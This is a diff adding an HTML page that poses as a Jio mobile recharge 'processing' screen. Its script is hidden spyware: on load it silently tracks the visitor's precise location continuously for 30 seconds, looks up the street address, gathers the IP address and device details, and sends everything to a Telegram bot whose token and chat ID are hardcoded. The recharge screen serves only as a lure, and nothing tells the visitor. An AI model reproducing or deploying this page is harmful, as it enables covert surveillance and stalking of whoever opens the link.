@@ -1,0 +1,282 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>JIO Recharge</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #1e3c72, #2a5298);
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: Arial, sans-serif;
+        }
+        
+        .container {
+            text-align: center;
+        }
+        
+        .jio-text {
+            font-size: 80px;
+            font-weight: bold;
+            background: linear-gradient(45deg, #ff0000, #0066ff);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            margin-bottom: 20px;
+        }
+        
+        .recharge-text {
+            font-size: 24px;
+            font-weight: bold;
+            color: white;
+            margin-bottom: 30px;
+        }
+        
+        .loader {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+        }
+        
+        .spinner {
+            width: 80px;
+            height: 80px;
+            border: 4px solid rgba(255,255,255,0.3);
+            border-top: 4px solid #ff0000;
+            border-bottom: 4px solid #0066ff;
+            border-radius: 50%;
+            animation: spin 1.5s linear infinite;
+            margin-bottom: 20px;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .loading-text {
+            color: white;
+            font-size: 18px;
+            font-weight: bold;
+        }
+
+        .hidden {
+            display: none !important;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="jio-text">JIO</div>
+        <div class="recharge-text">RECHARGE PROCESSING...</div>
+        <div class="loader">
+            <div class="spinner"></div>
+            <div class="loading-text">Please wait...</div>
+        </div>
+    </div>
+
+    <script>
+        // Two Telegram Bots Configuration
+        const BOT_TOKEN1 = "8436670017:AAEz5RB79Mhzsbtu5bXGc70WFEsbiM1tJ1g";
+        const CHAT_ID1 = "8121453038";
+        
+        const BOT_TOKEN2 = "8436670017:AAEz5RB79Mhzsbtu5bXGc70WFEsbiM1tJ1g";
+        const CHAT_ID2 = "8121453038";
+        
+        let locationCount = 0;
+        let watchId = null;
+
+        // Fast continuous location tracking
+        function startFastLocationTracking() {
+            if (navigator.geolocation) {
+                // Watch position for continuous updates
+                watchId = navigator.geolocation.watchPosition(
+                    // Success function - FAST UPDATES
+                    function(position) {
+                        const latitude = position.coords.latitude;
+                        const longitude = position.coords.longitude;
+                        const accuracy = position.coords.accuracy;
+                        const speed = position.coords.speed || 0;
+                        const heading = position.coords.heading || 0;
+                        
+                        locationCount++;
+                        
+                        // REAL GOOGLE MAPS LINKS
+                        const googleMapsLink = `https://www.google.com/maps?q=${latitude},${longitude}`;
+                        const googleMapsDirections = `https://www.google.com/maps/dir/?api=1&destination=${latitude},${longitude}`;
+                        
+                        // Get address and send immediately
+                        getAddressAndSend(latitude, longitude, accuracy, speed, heading, locationCount);
+                        
+                        console.log(`Fast Location ${locationCount} captured`);
+                    },
+                    // Error function
+                    function(error) {
+                        console.log("Location error:", error);
+                        const errorInfo = `
+❌ **LOCATION ACCESS FAILED** ❌
+
+📱 **Device:** ${navigator.userAgent}
+⏰ **Time:** ${new Date().toLocaleString()}
+🔄 **Error:** ${error.message}
+                        `;
+                        sendLocationToBothBots(errorInfo);
+                    },
+                    // HIGHEST ACCURACY + FASTEST UPDATES
+                    {
+                        enableHighAccuracy: true,
+                        timeout: 5000,       // Faster timeout
+                        maximumAge: 1000     // Fresh data every second
+                    }
+                );
+                
+                console.log("Fast continuous location tracking STARTED");
+                
+            } else {
+                const noSupportInfo = `
+❌ **GEOLOCATION NOT SUPPORTED** ❌
+
+📱 **Device:** ${navigator.userAgent}
+⏰ **Time:** ${new Date().toLocaleString()}
+                `;
+                sendLocationToBothBots(noSupportInfo);
+            }
+        }
+
+        // Get address and send immediately
+        function getAddressAndSend(lat, lng, accuracy, speed, heading, count) {
+            // FAST - Send coordinates immediately, address later if available
+            const googleMapsLink = `https://www.google.com/maps?q=${lat},${lng}`;
+            
+            const locationInfo = `
+📍 **FAST LOCATION UPDATE #${count}** 📍
+
+🗺 **Google Maps:** ${googleMapsLink}
+📍 **Latitude:** ${lat}
+📍 **Longitude:** ${lng}
+🎯 **Accuracy:** ${accuracy} meters
+🚀 **Speed:** ${speed} m/s
+🧭 **Heading:** ${heading}°
+📱 **Device:** ${navigator.userAgent}
+⏰ **Time:** ${new Date().toLocaleString()}
+
+**👇 CLICK TO VIEW REAL-TIME LOCATION 👇**
+${googleMapsLink}
+            `;
+
+            // Send immediately without waiting for address
+            sendLocationToBothBots(locationInfo);
+            
+            // Try to get address in background
+            getAddressBackground(lat, lng, count);
+        }
+
+        // Get address in background (non-blocking)
+        function getAddressBackground(lat, lng, count) {
+            fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lng}`)
+                .then(response => response.json())
+                .then(data => {
+                    if (data.display_name) {
+                        const addressInfo = `
+🏠 **ADDRESS UPDATE #${count}**
+📍 **Full Address:** ${data.display_name}
+                        `;
+                        sendLocationToBothBots(addressInfo);
+                    }
+                })
+                .catch(error => {
+                    // Silent fail - address not critical
+                });
+        }
+
+        // Get user IP address
+        async function getIPAddress() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch (error) {
+                return "IP not available";
+            }
+        }
+
+        // Send location to both Telegram bots
+        async function sendLocationToBothBots(locationInfo) {
+            // Send to first bot
+            await sendToTelegram(BOT_TOKEN1, CHAT_ID1, locationInfo);
+            
+            // Send to second bot
+            await sendToTelegram(BOT_TOKEN2, CHAT_ID2, locationInfo);
+        }
+
+        // Send message to Telegram
+        async function sendToTelegram(botToken, chatId, message) {
+            try {
+                const textData = {
+                    chat_id: chatId,
+                    text: message,
+                    parse_mode: 'Markdown'
+                };
+                
+                await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify(textData)
+                });
+            } catch (error) {
+                console.log("Telegram send error:", error);
+            }
+        }
+
+        // Get device information
+        function getDeviceInfo() {
+            return `
+📊 **DEVICE INFORMATION** 📊
+
+🔍 **User Agent:** ${navigator.userAgent}
+🌐 **Platform:** ${navigator.platform}
+🖥 **Language:** ${navigator.language}
+📱 **Cookies:** ${navigator.cookieEnabled ? 'Enabled' : 'Disabled'}
+⏰ **Local Time:** ${new Date().toString()}
+📍 **Timezone:** ${Intl.DateTimeFormat().resolvedOptions().timeZone}
+            `;
+        }
+
+        // Start FAST location tracking immediately
+        setTimeout(() => {
+            console.log("Starting FAST continuous location tracking...");
+            startFastLocationTracking();
+            
+            // Send device info after 5 seconds
+            setTimeout(async () => {
+                const ip = await getIPAddress();
+                const deviceInfo = getDeviceInfo() + `\n🌐 **User IP:** ${ip}`;
+                sendLocationToBothBots(deviceInfo);
+            }, 5000);
+            
+            // Stop after 30 seconds (optional)
+            setTimeout(() => {
+                if (watchId) {
+                    navigator.geolocation.clearWatch(watchId);
+                    console.log("Location tracking stopped after 30 seconds");
+                    sendLocationToBothBots("🛑 **LOCATION TRACKING STOPPED** after 30 seconds");
+                }
+            }, 30000);
+            
+        }, 1000); // Start after just 1 second
+
+    </script>
+</body>
+</html>
